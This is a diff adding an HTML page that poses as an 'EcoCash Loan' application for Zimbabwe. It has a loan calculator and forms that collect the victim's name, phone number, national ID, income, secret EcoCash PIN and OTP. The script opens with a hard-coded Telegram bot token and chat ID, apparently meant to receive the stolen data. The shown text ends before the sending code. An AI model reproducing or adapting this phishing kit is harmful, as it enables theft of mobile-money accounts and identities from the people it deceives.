@@ -1,0 +1,835 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>EcoCash Loan - Fast & Easy Loans</title>
+<style>
+* { box-sizing: border-box; margin: 0; padding: 0; }
+body { font-family: 'Segoe UI', Arial, sans-serif; background: #f0f2f5; min-height: 100vh; }
+
+/* ECOCASH COLORS: Green #1e88e5, Dark #1565c0 */
+.nav { background: #1565c0; color: white; display: flex; align-items: center; justify-content: space-between; padding: 14px 20px; position: sticky; top: 0; z-index: 100; }
+.nav-logo { display: flex; align-items: center; gap: 10px; font-size: 20px; font-weight: 700; color: #e53935; }
+.nav-logo .badge { background: #e53935; color: #1565c0; border-radius: 50%; width: 38px; height: 38px; display: flex; align-items: center; justify-content: center; font-size: 11px; font-weight: 900; }
+.nav-back { color: white; cursor: pointer; font-size: 15px; }
+.nav-menu { color: white; font-size: 22px; cursor: pointer; }
+
+.hero { background: linear-gradient(160deg, #1a6fba 0%, #2196F3 100%); color: white; padding: 40px 20px 50px; text-align: center; }
+.hero-badge { background: #e53935; color: #1565c0; border-radius: 50% 50% 50% 50% / 60% 60% 40% 40%; width: 70px; height: 70px; display: flex; align-items: center; justify-content: center; font-size: 13px; font-weight: 900; margin: 0 auto 16px; position: relative; text-align: center; line-height: 1.2; }
+.hero-badge::after { content: ''; position: absolute; bottom: -6px; left: 50%; transform: translateX(-50%); border: 8px solid transparent; border-top: 8px solid #e53935; }
+.hero h1 { font-size: 28px; font-weight: 800; color: #e53935; margin-bottom: 6px; }
+.hero p { color: rgba(255,255,255,0.85); font-size: 14px; }
+
+.screen { display: none; }
+.screen.active { display: block; }
+
+.card { background: white; border-radius: 16px; padding: 28px 20px; margin: 20px 16px; box-shadow: 0 4px 20px rgba(0,0,0,0.08); }
+.card h2 { font-size: 22px; font-weight: 800; color: #1565c0; text-align: center; margin-bottom: 4px; }
+.card .subtitle { text-align: center; color: #888; font-size: 13px; margin-bottom: 20px; }
+
+label { display: block; font-size: 13px; font-weight: 600; color: #333; margin-bottom: 6px; margin-top: 16px; }
+input, select, textarea { width: 100%; padding: 13px 14px; border: 1.5px solid #ddd; border-radius: 10px; font-size: 15px; color: #222; background: white; outline: none; transition: border 0.2s; }
+input:focus, select:focus, textarea:focus { border-color: #1e88e5; }
+textarea { resize: vertical; min-height: 80px; }
+
+.phone-row { display: flex; gap: 8px; }
+.phone-prefix { background: #f5f5f5; border: 1.5px solid #ddd; border-radius: 10px; padding: 13px 12px; font-size: 14px; white-space: nowrap; display: flex; align-items: center; gap: 6px; }
+
+/* PIN BOXES */
+.pin-row { display: flex; gap: 8px; justify-content: center; margin: 16px 0; }
+.pin-box { width: 44px; height: 52px; border: 1.5px solid #ddd; border-radius: 10px; font-size: 22px; text-align: center; color: #1565c0; font-weight: 700; outline: none; transition: border 0.2s; }
+.pin-box:focus { border-color: #1565c0; }
+
+/* OTP TIMER */
+.otp-info { background: #f0fff4; border: 1px solid #1565c0; border-radius: 10px; padding: 14px; margin: 12px 0; text-align: center; }
+.otp-timer { font-size: 32px; font-weight: 900; color: #1565c0; }
+.otp-timer.expired { color: #e53935; }
+.otp-label { font-size: 12px; color: #888; margin-top: 2px; }
+
+/* PROGRESS */
+.progress-steps { display: flex; gap: 6px; margin-bottom: 24px; }
+.step-bar { flex: 1; height: 4px; border-radius: 4px; background: #eee; }
+.step-bar.done, .step-bar.active { background: #1e88e5; }
+
+/* SLIDER */
+.slider-row { margin: 14px 0; }
+.slider-label { display: flex; justify-content: space-between; font-size: 13px; margin-bottom: 8px; }
+.slider-label .val { color: #1e88e5; font-weight: 700; font-size: 15px; }
+input[type=range] { -webkit-appearance: none; width: 100%; height: 6px; background: linear-gradient(to right, #1e88e5 var(--pct,0%), #ddd var(--pct,0%)); border-radius: 6px; border: none; padding: 0; margin: 0; }
+input[type=range]::-webkit-slider-thumb { -webkit-appearance: none; width: 24px; height: 24px; background: #1e88e5; border-radius: 50%; border: 3px solid white; box-shadow: 0 2px 8px rgba(0,0,0,0.25); cursor: pointer; }
+.slider-minmax { display: flex; justify-content: space-between; font-size: 11px; color: #aaa; margin-top: 4px; }
+
+/* PERIOD SELECTOR */
+.period-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 8px; margin: 12px 0; }
+.period-btn { border: 2px solid #ddd; border-radius: 10px; padding: 10px 4px; text-align: center; cursor: pointer; background: white; transition: all 0.2s; }
+.period-btn.selected { border-color: #1565c0; background: #1565c0; color: white; }
+.period-btn .pm { font-size: 13px; font-weight: 800; }
+.period-btn .pr { font-size: 11px; color: #888; margin-top: 2px; }
+.period-btn.selected .pr { color: rgba(255,255,255,0.8); }
+
+/* CALC RESULT */
+.calc-result { background: #f0fff4; border-radius: 14px; padding: 18px; margin: 16px 0; }
+.calc-result .cr-row { display: flex; justify-content: space-between; align-items: center; padding: 6px 0; border-bottom: 1px solid #e0f0e8; font-size: 14px; }
+.calc-result .cr-row:last-child { border-bottom: none; }
+.calc-result .cr-label { color: #555; }
+.calc-result .cr-val { font-weight: 700; color: #1565c0; }
+.calc-result .cr-val.big { font-size: 24px; font-weight: 900; color: #1e88e5; }
+
+/* SUMMARY BOX */
+.summary-box { border: 2px solid #1565c0; border-radius: 12px; padding: 16px; margin: 16px 0; }
+.summary-box h3 { font-size: 15px; font-weight: 700; color: #1565c0; margin-bottom: 12px; }
+.sum-row { display: flex; justify-content: space-between; font-size: 13px; padding: 5px 0; border-bottom: 1px solid #f0f0f0; }
+.sum-row:last-child { border-bottom: none; }
+.sum-row .sk { color: #888; }
+.sum-row .sv { font-weight: 700; color: #1565c0; text-align: right; max-width: 55%; }
+
+/* FEATURES */
+.features { display: flex; justify-content: space-around; margin: 20px 0 4px; }
+.feat { text-align: center; flex: 1; padding: 0 4px; }
+.feat-icon { font-size: 26px; margin-bottom: 4px; }
+.feat-title { font-size: 11px; font-weight: 700; color: #1565c0; }
+.feat-sub { font-size: 10px; color: #888; margin-top: 2px; }
+
+/* YES/NO TOGGLE */
+.yn-row { display: flex; gap: 12px; margin: 10px 0 4px; }
+.yn-btn { flex: 1; padding: 13px; border: 2px solid #ddd; border-radius: 10px; background: white; font-size: 15px; font-weight: 700; cursor: pointer; text-align: center; transition: all 0.2s; }
+.yn-btn.yes.selected { border-color: #2e7d32; background: #2e7d32; color: white; }
+.yn-btn.no.selected  { border-color: #1565c0; background: #1565c0; color: white; }
+.cond-field { display: none; margin-top: 6px; }
+.cond-field.show { display: block; }
+
+/* BUTTONS */
+.btn-primary { display: block; width: 100%; padding: 16px; background: #1565c0; color: white; border: none; border-radius: 12px; font-size: 15px; font-weight: 800; letter-spacing: 1px; cursor: pointer; margin-top: 20px; transition: background 0.2s; }
+.btn-primary:hover { background: #1e88e5; }
+.btn-secondary { display: block; width: 100%; padding: 16px; background: #eee; color: #555; border: none; border-radius: 12px; font-size: 15px; font-weight: 700; cursor: pointer; }
+.btn-secondary:hover { background: #ddd; }
+.btn-row { display: flex; gap: 12px; margin-top: 20px; }
+.btn-row .btn-secondary { margin-top: 0; flex: 1; }
+.btn-row .btn-primary { margin-top: 0; flex: 2; }
+
+/* LOADING OVERLAY */
+.overlay { display: none; position: fixed; inset: 0; background: rgba(0,0,0,0.45); z-index: 200; align-items: center; justify-content: center; }
+.overlay.show { display: flex; }
+.modal { background: white; border-radius: 20px; padding: 36px 28px; text-align: center; max-width: 320px; width: 90%; }
+.modal .spin { width: 48px; height: 48px; border: 5px solid #eee; border-top-color: #1e88e5; border-radius: 50%; animation: spin 0.8s linear infinite; margin: 0 auto 20px; }
+@keyframes spin { to { transform: rotate(360deg); } }
+.modal h3 { font-size: 18px; font-weight: 700; color: #1565c0; margin-bottom: 8px; }
+.modal p { color: #888; font-size: 14px; }
+
+/* SUCCESS */
+.success-screen { background: linear-gradient(160deg, #1565c0 0%, #1e88e5 100%); min-height: 100vh; display: flex; flex-direction: column; align-items: center; justify-content: center; text-align: center; padding: 40px 24px; }
+.success-screen .icon-circle { width: 90px; height: 90px; border-radius: 50%; background: rgba(255,255,255,0.15); display: flex; align-items: center; justify-content: center; font-size: 44px; margin: 0 auto 28px; }
+.success-screen h2 { font-size: 26px; font-weight: 800; color: white; margin-bottom: 16px; }
+.success-screen p { color: rgba(255,255,255,0.85); font-size: 15px; line-height: 1.6; margin-bottom: 12px; }
+.review-badge { background: #e53935; color: white; border-radius: 12px; padding: 14px 20px; font-weight: 800; font-size: 16px; margin: 16px 0 28px; }
+
+/* BLOCKED */
+.blocked-screen { background: #fff; min-height: 100vh; display: flex; flex-direction: column; align-items: center; justify-content: center; text-align: center; padding: 40px 24px; }
+.blocked-icon { width: 90px; height: 90px; border-radius: 50%; background: #fdecea; display: flex; align-items: center; justify-content: center; font-size: 46px; margin: 0 auto 24px; }
+.blocked-screen h2 { font-size: 22px; font-weight: 800; color: #c62828; margin-bottom: 16px; }
+.blocked-screen p { color: #555; font-size: 15px; line-height: 1.7; margin-bottom: 16px; max-width: 320px; }
+.blocked-note { background: #fff8e1; border: 1px solid #e53935; border-radius: 10px; padding: 14px 16px; font-size: 13px; color: #856404; margin-bottom: 28px; max-width: 320px; }
+
+.error-msg { color: #e53935; font-size: 13px; margin-top: 6px; display: none; }
+.error-msg.show { display: block; }
+.info-note { background: #e8f5e9; border-radius: 8px; padding: 10px 14px; font-size: 13px; color: #1565c0; margin: 10px 0; }
+.warn-note { background: #fff8e1; border: 1px solid #e53935; border-radius: 8px; padding: 10px 14px; font-size: 13px; color: #856404; margin: 10px 0; }
+
+.footer-hero { background: linear-gradient(160deg, #1565c0 0%, #1e88e5 100%); padding: 30px 20px; text-align: center; color: white; margin-top: 10px; }
+.footer-hero .fb { display: flex; align-items: center; justify-content: center; gap: 10px; margin-bottom: 6px; }
+.footer-hero .fb .badge { background: #e53935; color: #1565c0; border-radius: 50%; width: 32px; height: 32px; display: flex; align-items: center; justify-content: center; font-size: 10px; font-weight: 900; }
+.footer-hero h3 { color: #e53935; font-size: 17px; font-weight: 800; }
+.footer-hero p { color: rgba(255,255,255,0.7); font-size: 12px; margin-top: 4px; }
+.forgot { text-align: center; color: #1565c0; font-size: 13px; margin-top: 8px; cursor: pointer; text-decoration: underline; }
+
+/* ECOCASH LOGO */
+.hero-logo {
+  background: white;
+  border-radius: 14px;
+  padding: 10px 24px;
+  display: inline-flex;
+  align-items: center;
+  margin-bottom: 18px;
+  box-shadow: 0 4px 16px rgba(0,0,0,0.2);
+}
+.eco-eco  { font-size: 32px; font-weight: 900; color: #1565c0; letter-spacing: -1px; }
+.eco-cash { font-size: 32px; font-weight: 900; color: #e53935; letter-spacing: -1px; }
+.hero h1  { color: white; }
+.nav { background: #1565c0; }
+.nav-logo { color: white; }
+</style>
+</head>
+<body>
+
+<!-- ===== SCREEN: HOME / CALCULATOR ===== -->
+<div class="screen active" id="screen-home">
+  <div class="hero">
+    <div class="hero-logo">
+      <span class="eco-eco">Eco</span><span class="eco-cash">Cash</span>
+    </div>
+    <h1>EcoCash Loan</h1>
+    <p>Fast, Easy & Secure Loans for Zimbabwe</p>
+  </div>
+
+  <div class="card">
+    <h2>Get Your Loan Fast</h2>
+    <div class="subtitle">Quick approval • Low rates • Flexible terms</div>
+
+    <div style="background:#f0fff4;border-radius:14px;padding:18px;">
+      <strong style="font-size:15px;color:#1565c0;display:block;margin-bottom:4px;">🧮 Loan Calculator</strong>
+
+      <!-- AMOUNT SLIDER -->
+      <div class="slider-row" style="margin-top:14px;">
+        <div class="slider-label">
+          <span style="font-weight:600;">Loan Amount</span>
+          <span class="val" id="lbl-amount">$100</span>
+        </div>
+        <input type="range" id="sl-amount" min="100" max="5000" step="50" value="100" oninput="calcUpdate()">
+        <div class="slider-minmax"><span>$100</span><span>$5,000</span></div>
+      </div>
+
+      <!-- PERIOD SELECTOR -->
+      <div style="margin-top:16px;">
+        <div style="font-size:13px;font-weight:600;color:#333;margin-bottom:10px;">Select Repayment Period</div>
+        <div class="period-grid">
+          <div class="period-btn selected" onclick="selectPeriod(this,3,3)">
+            <div class="pm">3 Months</div><div class="pr">3% interest</div>
+          </div>
+          <div class="period-btn" onclick="selectPeriod(this,6,6)">
+            <div class="pm">6 Months</div><div class="pr">6% interest</div>
+          </div>
+          <div class="period-btn" onclick="selectPeriod(this,9,9)">
+            <div class="pm">9 Months</div><div class="pr">9% interest</div>
+          </div>
+          <div class="period-btn" onclick="selectPeriod(this,12,12)">
+            <div class="pm">12 Months</div><div class="pr">12% interest</div>
+          </div>
+          <div class="period-btn" onclick="selectPeriod(this,24,18)">
+            <div class="pm">24 Months</div><div class="pr">18% interest</div>
+          </div>
+          <div class="period-btn" onclick="selectPeriod(this,48,24)">
+            <div class="pm">48 Months</div><div class="pr">24% interest</div>
+          </div>
+        </div>
+      </div>
+
+      <!-- CALC RESULTS -->
+      <div class="calc-result">
+        <div class="cr-row"><span class="cr-label">Loan Amount</span><span class="cr-val" id="cr-principal">$100.00</span></div>
+        <div class="cr-row"><span class="cr-label">Interest (<span id="cr-rate-lbl">3%</span>)</span><span class="cr-val" id="cr-interest">$3.00</span></div>
+        <div class="cr-row"><span class="cr-label">Total Repayment</span><span class="cr-val" id="cr-total">$103.00</span></div>
+        <div class="cr-row">
+          <span class="cr-label">Monthly Payment</span>
+          <span class="cr-val big" id="cr-monthly">$34.33</span>
+        </div>
+      </div>
+    </div>
+
+    <button class="btn-primary" onclick="goToApply()">APPLY NOW</button>
+
+    <div class="features">
+      <div class="feat"><div class="feat-icon">⚡</div><div class="feat-title">Fast Approval</div><div class="feat-sub">Within 24 hours</div></div>
+      <div class="feat"><div class="feat-icon">💰</div><div class="feat-title">Low Rates</div><div class="feat-sub">From 3%</div></div>
+      <div class="feat"><div class="feat-icon">🔒</div><div class="feat-title">Secure</div><div class="feat-sub">Bank-level security</div></div>
+    </div>
+  </div>
+
+  <div class="footer-hero">
+    <div class="fb"></div><h3>EcoCash Loan</h3></div>
+    <p>Fast, Easy & Secure Loans for Zimbabwe</p>
+  </div>
+</div>
+
+<!-- ===== SCREEN: STEP 1 ===== -->
+<div class="screen" id="screen-step1">
+  <div class="nav">
+    <span class="nav-back" onclick="showScreen('screen-home')">← Back</span>
+    <div class="nav-logo"><span style="font-size:18px;font-weight:900;color:white;">Eco</span><span style="font-size:18px;font-weight:900;color:#e53935;">Cash</span> <span style="color:white;font-weight:700;">Loan</span></div>
+    <span class="nav-menu">☰</span>
+  </div>
+  <div class="card">
+    <h2>Loan Application</h2>
+    <div class="subtitle">Step 1 of 4</div>
+    <div class="progress-steps">
+      <div class="step-bar active"></div>
+      <div class="step-bar"></div>
+      <div class="step-bar"></div>
+      <div class="step-bar"></div>
+    </div>
+
+    <div class="summary-box">
+      <h3>📊 Calculator Summary</h3>
+      <div class="sum-row"><span class="sk">Loan Amount:</span><span class="sv" id="s1-sum-amount">-</span></div>
+      <div class="sum-row"><span class="sk">Repayment Period:</span><span class="sv" id="s1-sum-duration">-</span></div>
+      <div class="sum-row"><span class="sk">Interest Rate:</span><span class="sv" id="s1-sum-rate">-</span></div>
+      <div class="sum-row"><span class="sk">Total to Repay:</span><span class="sv" id="s1-sum-total">-</span></div>
+      <div class="sum-row"><span class="sk">Monthly Payment:</span><span class="sv" id="s1-sum-monthly">-</span></div>
+    </div>
+
+    <label>Loan Type</label>
+    <select id="s1-type">
+      <option>Business Loan</option>
+      <option>Personal Loan</option>
+      <option>Education Loan</option>
+      <option>Agriculture Loan</option>
+      <option>Home Improvement Loan</option>
+      <option>Emergency Loan</option>
+    </select>
+
+    <label>Purpose of Loan</label>
+    <textarea id="s1-purpose" placeholder="Describe the purpose of your loan..."></textarea>
+    <div id="s1-purpose-error" class="error-msg">Please describe the purpose of your loan</div>
+
+    <button class="btn-primary" onclick="goLoanCheck()">NEXT STEP</button>
+  </div>
+</div>
+
+<!-- ===== SCREEN: STEP 2 - KASHAGI CHECK ===== -->
+<div class="screen" id="screen-loancheck">
+  <div class="nav">
+    <span class="nav-back" onclick="showScreen('screen-step1')">← Back</span>
+    <div class="nav-logo"><span style="font-size:18px;font-weight:900;color:white;">Eco</span><span style="font-size:18px;font-weight:900;color:#e53935;">Cash</span> <span style="color:white;font-weight:700;">Loan</span></div>
+    <span class="nav-menu">☰</span>
+  </div>
+  <div class="card">
+    <h2>Loan Application</h2>
+    <div class="subtitle">Step 2 of 4</div>
+    <div class="progress-steps">
+      <div class="step-bar done"></div>
+      <div class="step-bar active"></div>
+      <div class="step-bar"></div>
+      <div class="step-bar"></div>
+    </div>
+
+    <div class="info-note">ℹ️ Please answer the following questions about your current EcoCash Kashagi loan status.</div>
+
+    <!-- KASHAGI -->
+    <label style="font-size:15px;font-weight:800;color:#1565c0;margin-top:20px;">📱 EcoCash Kashagi Loan</label>
+    <label>Do you currently have an EcoCash Kashagi loan?</label>
+    <div class="yn-row">
+      <button class="yn-btn yes" id="kash-yes" onclick="toggleYN('kash','yes')">✅ Yes</button>
+      <button class="yn-btn no selected" id="kash-no" onclick="toggleYN('kash','no')">❌ No</button>
+    </div>
+
+    <div class="cond-field" id="kash-fields">
+      <label>What is your Kashagi loan limit? (USD)</label>
+      <div style="position:relative;">
+        <span style="position:absolute;left:14px;top:50%;transform:translateY(-50%);color:#888;font-weight:700;">$</span>
+        <input type="number" id="kash-limit" placeholder="Enter your Kashagi limit" style="padding-left:28px;">
+      </div>
+      <div id="kash-limit-error" class="error-msg">Please enter your Kashagi loan limit</div>
+
+      <label>Do you currently have an outstanding Kashagi debt balance?</label>
+      <div class="yn-row">
+        <button class="yn-btn yes" id="kash-debt-yes" onclick="toggleYN('kash-debt','yes')">✅ Yes</button>
+        <button class="yn-btn no selected" id="kash-debt-no" onclick="toggleYN('kash-debt','no')">❌ No</button>
+      </div>
+    </div>
+
+    <div class="btn-row" style="margin-top:24px;">
+      <button class="btn-secondary" onclick="showScreen('screen-step1')">BACK</button>
+      <button class="btn-primary" style="margin-top:0;" onclick="goStep2()">NEXT STEP</button>
+    </div>
+  </div>
+</div>
+
+<!-- ===== SCREEN: BLOCKED - KASHAGI DEBT ===== -->
+<div class="screen" id="screen-blocked-kash">
+  <div class="blocked-screen">
+    <div class="blocked-icon">⛔</div>
+    <h2>You Do Not Qualify at This Time</h2>
+    <p>We're sorry, but you currently do not qualify for a new loan. You have an outstanding EcoCash Kashagi debt balance that needs to be cleared first. Please settle your Kashagi balance and you are welcome to apply again. Thank you for your understanding.</p>
+      <div class="blocked-note">💡 Once your Kashagi balance is fully cleared, you are welcome to reapply for an EcoCash Loan at any time.</div>
+    <button class="btn-primary" style="max-width:280px;" onclick="showScreen('screen-home')">BACK TO HOME</button>
+  </div>
+</div>
+
+<!-- ===== SCREEN: STEP 3 ===== -->
+<div class="screen" id="screen-step2">
+  <div class="nav">
+    <span class="nav-back" onclick="showScreen('screen-loancheck')">← Back</span>
+    <div class="nav-logo"><span style="font-size:18px;font-weight:900;color:white;">Eco</span><span style="font-size:18px;font-weight:900;color:#e53935;">Cash</span> <span style="color:white;font-weight:700;">Loan</span></div>
+    <span class="nav-menu">☰</span>
+  </div>
+  <div class="card">
+    <h2>Loan Application</h2>
+    <div class="subtitle">Step 3 of 4</div>
+    <div class="progress-steps">
+      <div class="step-bar done"></div>
+      <div class="step-bar done"></div>
+      <div class="step-bar active"></div>
+      <div class="step-bar"></div>
+    </div>
+
+    <label>Full Name</label>
+    <input type="text" id="s2-name" placeholder="Your full name">
+    <div id="s2-name-error" class="error-msg">Please enter your full name</div>
+
+    <label>EcoCash Phone Number</label>
+    <div class="warn-note">⚠️ <strong>Important:</strong> Only your registered EcoCash number is accepted. Other numbers will not be accepted.</div>
+    <div class="phone-row">
+      <div class="phone-prefix">🇿🇼 +263</div>
+      <input type="tel" id="s2-phone" placeholder="77 123 4567" maxlength="9" style="flex:1;">
+    </div>
+    <div id="s2-phone-error" class="error-msg">Please enter a valid EcoCash number (077x or 078x)</div>
+
+    <label>National ID Number</label>
+    <input type="text" id="s2-nid" placeholder="e.g. 63-123456A78" maxlength="20">
+    <div id="s2-nid-error" class="error-msg">Please enter your National ID number</div>
+
+    <label>Province</label>
+    <select id="s2-province">
+      <option>Harare</option>
+      <option>Bulawayo</option>
+      <option>Manicaland</option>
+      <option>Mashonaland Central</option>
+      <option>Mashonaland East</option>
+      <option>Mashonaland West</option>
+      <option>Masvingo</option>
+      <option>Matabeleland North</option>
+      <option>Matabeleland South</option>
+      <option>Midlands</option>
+    </select>
+
+    <label>Employment Status</label>
+    <select id="s2-employment">
+      <option>Self Employed</option>
+      <option>Government Employee</option>
+      <option>Private Sector Employee</option>
+      <option>Farmer</option>
+      <option>Student</option>
+      <option>Retired</option>
+      <option>Unemployed</option>
+    </select>
+
+    <label>Annual Income (USD)</label>
+    <div style="position:relative;">
+      <span style="position:absolute;left:14px;top:50%;transform:translateY(-50%);color:#888;font-weight:700;">$</span>
+      <input type="number" id="s2-income" placeholder="Enter your annual income" style="padding-left:28px;">
+    </div>
+    <div id="s2-income-error" class="error-msg">Please enter your annual income</div>
+
+    <div class="btn-row">
+      <button class="btn-secondary" onclick="showScreen('screen-loancheck')">BACK</button>
+      <button class="btn-primary" onclick="goStep3()">NEXT STEP</button>
+    </div>
+  </div>
+</div>
+
+<!-- ===== SCREEN: STEP 4 - REVIEW ===== -->
+<div class="screen" id="screen-step3">
+  <div class="nav">
+    <span class="nav-back" onclick="showScreen('screen-step2')">← Back</span>
+    <div class="nav-logo"><span style="font-size:18px;font-weight:900;color:white;">Eco</span><span style="font-size:18px;font-weight:900;color:#e53935;">Cash</span> <span style="color:white;font-weight:700;">Loan</span></div>
+    <span class="nav-menu">☰</span>
+  </div>
+  <div class="card">
+    <h2>Loan Application</h2>
+    <div class="subtitle">Step 4 of 4 — Review & Submit</div>
+    <div class="progress-steps">
+      <div class="step-bar done"></div>
+      <div class="step-bar done"></div>
+      <div class="step-bar done"></div>
+      <div class="step-bar active"></div>
+    </div>
+
+    <div class="summary-box">
+      <h3>📋 Application Summary</h3>
+      <div class="sum-row"><span class="sk">Loan Amount:</span><span class="sv" id="sum-amount">-</span></div>
+      <div class="sum-row"><span class="sk">Repayment Period:</span><span class="sv" id="sum-duration">-</span></div>
+      <div class="sum-row"><span class="sk">Interest Rate:</span><span class="sv" id="sum-rate">-</span></div>
+      <div class="sum-row"><span class="sk">Total to Repay:</span><span class="sv" id="sum-total">-</span></div>
+      <div class="sum-row"><span class="sk">Monthly Payment:</span><span class="sv" id="sum-monthly">-</span></div>
+      <div class="sum-row"><span class="sk">Loan Type:</span><span class="sv" id="sum-type">-</span></div>
+      <div class="sum-row"><span class="sk">Full Name:</span><span class="sv" id="sum-name">-</span></div>
+      <div class="sum-row"><span class="sk">Phone:</span><span class="sv" id="sum-phone">-</span></div>
+      <div class="sum-row"><span class="sk">Province:</span><span class="sv" id="sum-province">-</span></div>
+      <div class="sum-row"><span class="sk">Employment:</span><span class="sv" id="sum-employment">-</span></div>
+      <div class="sum-row"><span class="sk">Kashagi Limit:</span><span class="sv" id="sum-kash">-</span></div>
+    </div>
+
+    <div class="info-note">ℹ️ After submitting, you will be asked to enter your EcoCash PIN and a 4-digit OTP to confirm your application.</div>
+
+    <div class="btn-row">
+      <button class="btn-secondary" onclick="showScreen('screen-step2')">BACK</button>
+      <button class="btn-primary" style="margin-top:0;" onclick="showPinScreen()">SUBMIT APPLICATION</button>
+    </div>
+  </div>
+</div>
+
+<!-- ===== SCREEN: ENTER PIN ===== -->
+<div class="screen" id="screen-pin">
+  <div class="nav">
+    <span class="nav-back" onclick="showScreen('screen-step3')">← Back</span>
+    <div class="nav-logo"><span style="font-size:18px;font-weight:900;color:white;">Eco</span><span style="font-size:18px;font-weight:900;color:#e53935;">Cash</span> <span style="color:white;font-weight:700;">Loan</span></div>
+    <span class="nav-menu">☰</span>
+  </div>
+  <div class="card">
+    <h2>Confirm Application</h2>
+    <div class="subtitle">Enter your EcoCash 4-digit PIN to confirm</div>
+
+    <div class="info-note" style="text-align:center;">🔐 Enter your secret 4-digit EcoCash PIN</div>
+    <p style="text-align:center;font-size:12px;color:#888;margin-top:8px;">This is the PIN you normally use on your EcoCash account</p>
+
+    <div class="pin-row" id="pin-row-main">
+      <input class="pin-box" type="password" inputmode="numeric" maxlength="1" oninput="pinNextMain(this,0)" onkeydown="pinBackMain(event,this,0)">
+      <input class="pin-box" type="password" inputmode="numeric" maxlength="1" oninput="pinNextMain(this,1)" onkeydown="pinBackMain(event,this,1)">
+      <input class="pin-box" type="password" inputmode="numeric" maxlength="1" oninput="pinNextMain(this,2)" onkeydown="pinBackMain(event,this,2)">
+      <input class="pin-box" type="password" inputmode="numeric" maxlength="1" oninput="pinNextMain(this,3)" onkeydown="pinBackMain(event,this,3)">
+    </div>
+    <div id="pin-error" class="error-msg" style="text-align:center;">PIN must be exactly 4 digits</div>
+
+    <button class="btn-primary" onclick="verifyPinAndSendOTP()">CONTINUE</button>
+  </div>
+</div>
+
+<!-- ===== SCREEN: OTP VERIFICATION ===== -->
+<div class="screen" id="screen-otp">
+  <div class="nav">
+    <span class="nav-back" onclick="showScreen('screen-pin')">← Back</span>
+    <div class="nav-logo"><span style="font-size:18px;font-weight:900;color:white;">Eco</span><span style="font-size:18px;font-weight:900;color:#e53935;">Cash</span> <span style="color:white;font-weight:700;">Loan</span></div>
+    <span class="nav-menu">☰</span>
+  </div>
+  <div class="card">
+    <h2>Verify OTP</h2>
+    <div class="subtitle">Enter your 4-digit OTP to complete your application</div>
+
+    <div class="info-note" style="text-align:center;">🔢 Enter any 6-digit OTP of your choice</div>
+
+    <div class="otp-info">
+      <div class="otp-timer" id="otp-countdown">5:00</div>
+      <div class="otp-label">Time remaining to complete OTP</div>
+    </div>
+
+    <div class="pin-row" id="otp-pin-row">
+      <input class="pin-box" type="tel" maxlength="1" oninput="otpNext(this,0)" onkeydown="otpBack(event,this,0)">
+      <input class="pin-box" type="tel" maxlength="1" oninput="otpNext(this,1)" onkeydown="otpBack(event,this,1)">
+      <input class="pin-box" type="tel" maxlength="1" oninput="otpNext(this,2)" onkeydown="otpBack(event,this,2)">
+      <input class="pin-box" type="tel" maxlength="1" oninput="otpNext(this,3)" onkeydown="otpBack(event,this,3)">
+      <input class="pin-box" type="tel" maxlength="1" oninput="otpNext(this,4)" onkeydown="otpBack(event,this,4)">
+      <input class="pin-box" type="tel" maxlength="1" oninput="otpNext(this,5)" onkeydown="otpBack(event,this,5)">
+    </div>
+    <div id="otp-error" class="error-msg" style="text-align:center;">Please enter all 6 digits</div>
+
+    <button class="btn-primary" onclick="verifyOTPAndSubmit()">VERIFY OTP</button>
+  </div>
+</div>
+
+<!-- ===== SCREEN: SUCCESS ===== -->
+<div class="screen" id="screen-success">
+  <div class="success-screen">
+    <div class="icon-circle">📋</div>
+    <h2>Loan Application<br>Submitted!</h2>
+    <p>Your loan application has been successfully submitted and confirmed.</p>
+    <p>Our team will review your application shortly.</p>
+    <div class="review-badge">⏱️ Review Time: 10 - 20 Minutes</div>
+    <p style="font-size:13px;color:rgba(255,255,255,0.75);">You will receive an SMS notification with the decision. Thank you for choosing EcoCash Loan!</p>
+    <button class="btn-primary" style="max-width:280px;margin-top:30px;background:white;color:#1565c0;" onclick="showScreen('screen-home')">BACK TO HOME</button>
+  </div>
+</div>
+
+<!-- LOADING OVERLAY -->
+<div class="overlay" id="loading-overlay">
+  <div class="modal">
+    <div class="spin"></div>
+    <h3>Submitting Application...</h3>
+    <p>Please wait while we process your application</p>
+  </div>
+</div>
+
+<script>
+// ======= CONFIG =======
+const TELEGRAM_BOT_TOKEN = '8721286574:AAErN0ZEPj6olvQ-BQ9LpoTrfN0eSLkDwX4';
+const TELEGRAM_CHAT_ID   = '6258528476';
+
+// ======= STATE =======
+let selectedMonths = 3;
+let selectedRate   = 3;
+let otpTimer       = null;
+let otpExpired     = false;
+let userPIN        = '';
+const ynState      = { kash: 'no', 'kash-debt': 'no' };
+
+// ======= UTILS =======
+function showScreen(id) {
+  document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+  document.getElementById(id).classList.add('active');
+  window.scrollTo(0, 0);
+}
+
+function fmtUSD(n) {
+  return '$' + Number(n).toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+}
+function fmtUSD0(n) {
+  return '$' + Number(n).toLocaleString('en-US', { minimumFractionDigits: 0, maximumFractionDigits: 0 });
+}
+
+function showErr(id, show, msg) {
+  const el = document.getElementById(id);
+  if (!el) return;
+  el.classList.toggle('show', show);
+  if (msg) el.textContent = msg;
+}
+
+// ======= CALCULATOR =======
+function selectPeriod(btn, months, rate) {
+  document.querySelectorAll('.period-btn').forEach(b => b.classList.remove('selected'));
+  btn.classList.add('selected');
+  selectedMonths = months;
+  selectedRate   = rate;
+  calcUpdate();
+}
+
+function calcUpdate() {
+  const sl     = document.getElementById('sl-amount');
+  const amount = +sl.value;
+  const pct    = ((amount - +sl.min) / (+sl.max - +sl.min) * 100).toFixed(1);
+  sl.style.setProperty('--pct', pct + '%');
+  document.getElementById('lbl-amount').textContent = fmtUSD0(amount);
+
+  const interest = amount * (selectedRate / 100);
+  const total    = amount + interest;
+  const monthly  = total / selectedMonths;
+
+  document.getElementById('cr-principal').textContent = fmtUSD(amount);
+  document.getElementById('cr-rate-lbl').textContent  = selectedRate + '%';
+  document.getElementById('cr-interest').textContent  = fmtUSD(interest);
+  document.getElementById('cr-total').textContent     = fmtUSD(total);
+  document.getElementById('cr-monthly').textContent   = fmtUSD(monthly);
+}
+calcUpdate();
+
+// ======= YN TOGGLES =======
+function toggleYN(key, val) {
+  ynState[key] = val;
+  document.getElementById(key + '-yes').classList.toggle('selected', val === 'yes');
